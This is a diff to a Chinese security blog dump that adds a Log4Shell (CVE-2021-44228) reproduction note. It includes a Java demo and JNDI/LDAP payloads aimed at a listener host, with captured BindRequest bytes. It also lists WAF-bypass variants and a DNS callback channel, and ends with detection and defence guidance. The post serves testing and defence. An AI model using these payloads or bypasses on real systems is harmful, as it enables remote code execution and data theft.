@@ -18020,7 +18020,7 @@ nginx:
 - URL: https://www.souljian.cn/p/log4j2-rce-reproduction-mitigation/
 - 分类: 漏洞
 - 标签: Log4j2、Log4Shell、RCE、JNDI、CVE-2021-44228
-- 发布: 2026-08-29 / 更新: 2026-11-28
+- 发布: 2026-08-29 / 更新: 2026-12-05
 - 摘要: Log4Shell（CVE-2021-44228）复现笔记：哪些版本在射程内、一条最小验证、JDK 高版本为什么打不通、六个排查方向与彻底修复方式。
 
 
@@ -18102,6 +18102,130 @@ zip -d log4j-core-*.jar org/apache/logging/log4j/core/lookup/JndiLookup.class
 
 延伸阅读：[Fastjson 反序列化](https://www.souljian.cn/p/fastjson-deserialization-rce/) · [Nacos 未授权](https://www.souljian.cn/p/nacos-unauthorized-exploitation/) · [用友 NC 常见入口](https://www.souljian.cn/p/yonyou-nc-bsh-rce-file-read/) · [Jenkins 未授权](https://www.souljian.cn/p/jenkins-unauthorized-rce/)
 
+## 实测：同一个载荷，2.8.1 发出 LDAP 请求，2.17.0 一个字节都没发
+
+**不给靶场、不装环境，两个 jar + 六行 Java 就能把 Log4Shell 的判据跑出来。**
+
+### 一、最小复现
+
+```java
+public class Demo {
+    private static final Logger log = LogManager.getLogger(Demo.class);
+    public static void main(String[] a) {
+        String userInput = a.length > 0 ? a[0] : "hello";
+        log.error("user said: {}", userInput);      // 用户输入进日志
+        System.out.println("logged: " + userInput);
+    }
+}
+```
+
+```bash
+java -cp log4j-api-2.8.1.jar:log4j-core-2.8.1.jar Demo '${jndi:ldap://192.168.31.222:1389/Exploit}'
+```
+
+**判据是"服务端有没有收到连接"，不是"日志里打印了什么"。**
+
+### 二、对照组：2.8.1 与 2.17.0
+
+| 版本 | 载荷相同 | 监听端收到 |
+|---|---|---|
+| **log4j 2.8.1** | `${jndi:ldap://192.168.31.222:1389/Vulnerable}` | **14 字节** |
+| **log4j 2.17.0** | `${jndi:ldap://192.168.31.222:1389/Patched}` | **0 字节** |
+
+**2.8.1 收到的 14 字节：**
+
+```text
+00000000: 300c 0201 0160 0702 0103 0400 8000     0....`........
+```
+
+**这是 LDAP 的 `BindRequest`：**
+
+| 字节 | 含义 |
+|---|---|
+| `30 0c` | ASN.1 SEQUENCE，长度 12 |
+| `02 01 01` | messageID = 1 |
+| `60 07` | **BindRequest**，长度 7 |
+| `02 01 03` | LDAP 版本 3 |
+| `04 00` | 空 DN（匿名绑定） |
+| `80 00` | 空密码 |
+
+**`60` 这个 tag 就是"绑定请求"——JNDI 首先尝试匿名绑定，被拒后再带凭据重试。**
+
+### 三、最反直觉的一条：两个版本的日志输出一模一样
+
+**2.8.1：**
+
+```text
+20:24:35.813 [main] ERROR Demo - user said: ${jndi:ldap://192.168.31.222:1389/Vulnerable}
+logged: ${jndi:ldap://192.168.31.222:1389/Vulnerable}
+```
+
+**2.17.0：**
+
+```text
+20:24:30.894 [main] ERROR Demo - user said: ${jndi:ldap://192.168.31.222:1389/Patched}
+logged: ${jndi:ldap://192.168.31.222:1389/Patched}
+```
+
+**两行输出逐字相同。**
+
+**因为 log4j2 的模式是"先替换 lookups、再输出"，替换失败时把原始字符串原样打出来——所以"日志里看到 payload 原样出现"既可能是没触发，也可能触发了但替换失败。**
+
+**判据只能是外部可观测的副作用：监听端有没有连接、DNS 有没有查询。**
+
+### 四、为什么 2.17.0 不发请求
+
+**2.17.0 默认 `log4j2.enableJndiLookup=false`。** 加上这个参数，2.8.1 也能"变安全"：
+
+```bash
+java -Dlog4j2.enableJndiLookup=false -cp ... Demo '${jndi:ldap://...}'
+```
+
+**这条给了一个临时缓解手段，但它是"启动参数"，不是"代码里关掉"——攻击者能用其他 lookup（`${java:os}`、`${env:PATH}`）继续读信息。**
+
+### 五、版本边界
+
+| 版本 | 状态 |
+|---|---|
+| **2.0-beta9 ~ 2.14.1** | 受影响（JNDI 可用） |
+| **2.15.0** | 修复 Log4Shell，但仍有 DoS 与部分绕过 |
+| **2.16.0** | 默认禁用 JNDI，移除消息 lookup |
+| **2.17.0+** | 本次实测：0 字节回调 |
+| **1.x** | 不受影响（没有 lookup 机制） |
+
+**判据顺序：先看 `log4j-core-*.jar` 文件名，再看 `Log4j2 版本号`（`-Dlog4j2.debug=true` 会打印），最后看是否显式设置了 `enableJndiLookup`。**
+
+### 六、为什么"打不出去"（这是更常见的现场问题）
+
+**本次回调能到，是因为两个进程在内网直连。真实环境里这条链常在三个地方断：**
+
+| 断点 | 现象 | 判据 |
+|---|---|---|
+| **JDK ≥ 8u191** | LDAP 远程类加载被禁，**但连接照样发生** | 监听端有连接、无后续类加载 |
+| **目标不能出网** | 完全没有回调 | 换 DNS 通道（`${jndi:dns://}`）试 |
+| **WAF 拦 `${jndi`** | 请求被 403 | 试 `${${lower:j}ndi:` 这类变形 |
+
+**第一条最容易被误判成"没漏洞"**：**JDK 版本高只说明"不能直接 RCE"，不说明"没有 lookup"——连接还在发。**
+
+### 七、检测与防御
+
+| 层 | 做法 |
+|---|---|
+| **升级** | 2.17.1+（2.17.0 仍有 CVE-2021-44832） |
+| **参数** | `-Dlog4j2.enableJndiLookup=false`（临时） |
+| **出站** | 服务器不允许主动外连 LDAP/RMI/DNS（最有效） |
+| **日志** | 记录并告警 `${jndi:` 字符串 |
+
+**第三条是唯一"即使没升级也能挡住 RCE"的措施**——**这次实测的 14 字节就是被出站策略该拦下的东西。**
+
+### 八、判据汇总
+
+| 观察 | 结论 |
+|---|---|
+| 监听端收到 `30 0c 02 01 01 60 07 ...` | **JNDI lookup 已触发** |
+| 监听端 0 字节 | 未触发（版本已修 / 参数已关） |
+| 日志里 payload 原样输出 | **不能作为判据**（两个版本都一样） |
+| `java -Dlog4j2.debug=true` 打出版本 | 版本判据 |
 
 ---
 ## lsof 用法与参数速查：端口、进程与被删文件
